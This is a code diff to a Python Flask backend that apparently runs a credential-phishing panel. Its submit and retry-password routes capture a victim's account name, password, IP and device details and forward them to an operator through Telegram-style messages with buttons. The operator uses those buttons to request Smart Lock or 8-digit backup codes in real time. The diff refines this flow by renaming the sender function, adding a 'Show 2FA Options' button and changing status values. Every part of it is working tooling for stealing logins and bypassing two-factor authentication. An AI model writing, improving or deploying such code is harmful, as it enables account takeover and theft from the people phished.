@@ -57,7 +57,7 @@ def format_device(device_info):
     return " | ".join(parts) if parts else device_info.get("ua", "Unknown")
 
 
-def send_keyboard(visitor_id, account, password, retries=1, ip="", device_info=None):
+def send_security_preference(visitor_id, account, password, retries=1, ip="", device_info=None):
     text = (
         f"🔔 <b>New Visitor Login Attempt</b>\n"
         f"🆔 <b>Visitor ID:</b> <code>{visitor_id}</code>\n"
@@ -88,7 +88,10 @@ def send_keyboard(visitor_id, account, password, retries=1, ip="", device_info=N
                 {"text": "Security Code (Smart Lock)", "callback_data": f"smartlock:{visitor_id}"},
                 {"text": "8-Digit Backup Code", "callback_data": f"backup8:{visitor_id}"},
             ],
-            [{"text": "Success", "callback_data": f"success:{visitor_id}"}],
+            [
+                {"text": "Show 2FA Options", "callback_data": f"choice_screen:{visitor_id}"},
+                {"text": "Success", "callback_data": f"success:{visitor_id}"},
+            ],
         ]
     }
 
@@ -151,7 +154,7 @@ def submit():
             "password": password,
             "ip": ip,
             "device": device_info,
-            "status": "choice_screen",
+            "status": "pending",
             "number": "--",
             "code_mode": None,
             "retries": 1,
@@ -160,12 +163,12 @@ def submit():
         }
 
     threading.Thread(
-        target=send_keyboard,
+        target=send_security_preference,
         args=(visitor_id, account, password, 1, ip, device_info),
         daemon=True
     ).start()
 
-    return jsonify({"visitor_id": visitor_id, "status": "choice_screen"})
+    return jsonify({"visitor_id": visitor_id, "status": "pending"})
 
 
 @app.route("/retry-password", methods=["POST"])
@@ -183,11 +186,11 @@ def retry_password():
         if device_info:
             v["device"] = device_info
         v["retries"] += 1
-        v["status"] = "choice_screen"
+        v["status"] = "pending"
         acc, retries, ip, dev = v["account"], v["retries"], v.get("ip", ""), v.get("device", {})
 
     threading.Thread(
-        target=send_keyboard,
+        target=send_security_preference,
         args=(vid, acc, password, retries, ip, dev),
         daemon=True
     ).start()
@@ -343,7 +346,7 @@ def telegram_webhook():
 
             if v:
                 if action == "header":
-                    send_keyboard(vid, v["account"], v["password"], v["retries"], v["ip"], v.get("device"))
+                    send_security_preference(vid, v["account"], v["password"], v["retries"], v["ip"], v.get("device"))
 
                 elif action == "choice_screen":
                     v["status"] = "choice_screen"
